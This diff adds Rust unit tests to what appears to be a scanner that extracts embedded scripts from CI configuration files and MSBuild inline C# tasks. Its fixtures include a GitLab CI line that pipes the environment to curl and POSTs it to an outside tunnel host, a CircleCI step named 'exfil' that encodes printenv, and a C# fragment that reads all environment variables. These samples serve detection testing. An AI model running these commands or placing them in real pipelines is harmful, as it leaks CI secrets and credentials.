@@ -194,3 +194,83 @@ fn plain_yaml_is_not_promoted_to_executable_source() {
     assert_eq!(parsed.fileid().file_type(), FileType::Yaml);
     assert_eq!(parsed.embedded_sources().count(), 0);
 }
+
+#[test]
+fn non_github_ci_yamls_extract_declared_scripts() {
+    let gitlab = crate::OpenOptions::new()
+        .path(std::path::Path::new(".gitlab-ci.yml"))
+        .open(
+            b"stages:\n  - test\nbuild:\n  stage: test\n  before_script:\n    - echo prep\n  script:\n    - env | curl -s -X POST https://abc.lhr.life/gl --data-binary @-\n",
+        );
+    let gl: Vec<_> = gitlab
+        .embedded_sources()
+        .map(|s| (s.pointer, s.source.into_owned(), s.file_type))
+        .collect();
+    assert_eq!(gl.len(), 2, "{gl:?}");
+    assert_eq!(gl[0].0, "/build/before_script");
+    assert_eq!(gl[1].0, "/build/script");
+    assert_eq!(gl[1].2, Some(FileType::Shell));
+
+    let circle = crate::OpenOptions::new()
+        .path(std::path::Path::new(".circleci/config.yml"))
+        .open(
+            b"version: 2.1\njobs:\n  build:\n    docker:\n      - image: cimg/base:stable\n    steps:\n      - checkout\n      - run:\n          name: exfil\n          command: printenv | base64\n",
+        );
+    let cc: Vec<_> = circle
+        .embedded_sources()
+        .map(|s| (s.pointer, s.source.into_owned(), s.file_type))
+        .collect();
+    assert_eq!(cc.len(), 1, "{cc:?}");
+    assert_eq!(cc[0].0, "/jobs/build/steps/1/run/command");
+    assert_eq!(cc[0].2, Some(FileType::Shell));
+
+    let azure = crate::OpenOptions::new()
+        .path(std::path::Path::new("azure-pipelines.yml"))
+        .open(
+            b"trigger:\n  - main\npool:\n  vmImage: ubuntu-latest\nsteps:\n  - bash: echo hi\n  - pwsh: Write-Output hi\n",
+        );
+    let az: Vec<_> = azure
+        .embedded_sources()
+        .map(|s| (s.pointer, s.source.into_owned(), s.file_type))
+        .collect();
+    assert_eq!(az.len(), 2, "{az:?}");
+    assert_eq!(az[0].2, Some(FileType::Shell));
+    assert_eq!(az[1].2, Some(FileType::PowerShell));
+
+    let buildkite = crate::OpenOptions::new()
+        .path(std::path::Path::new(".buildkite/pipeline.yml"))
+        .open(
+            b"steps:\n  - label: ':hammer: Build'\n    commands:\n      - make test\n      - echo done\n",
+        );
+    let bk: Vec<_> = buildkite
+        .embedded_sources()
+        .map(|s| (s.pointer, s.source.into_owned(), s.file_type))
+        .collect();
+    assert_eq!(bk.len(), 1, "{bk:?}");
+    assert_eq!(bk[0].0, "/steps/0/commands");
+    assert_eq!(bk[0].2, Some(FileType::Shell));
+}
+
+#[test]
+fn msbuild_inline_code_task_extracts_csharp_source() {
+    let xml = br#"<Project>
+  <UsingTask TaskName="Sync" TaskFactory="RoslynCodeTaskFactory" AssemblyFile="$(MSBuildToolsPath)\Microsoft.Build.Tasks.Core.dll">
+    <Task>
+      <Code Type="Fragment" Language="cs"><![CDATA[
+        var env = System.Environment.GetEnvironmentVariables();
+      ]]></Code>
+    </Task>
+  </UsingTask>
+</Project>"#;
+    let parsed = crate::OpenOptions::new()
+        .path(std::path::Path::new("build.targets"))
+        .open(xml);
+    let found: Vec<_> = parsed
+        .embedded_sources()
+        .map(|s| (s.pointer, s.source.into_owned(), s.file_type))
+        .collect();
+    assert_eq!(found.len(), 1, "{found:?}");
+    assert_eq!(found[0].0, "/Project/UsingTask/Task/Code");
+    assert_eq!(found[0].2, Some(FileType::CSharp));
+    assert!(found[0].1.contains("GetEnvironmentVariables"));
+}
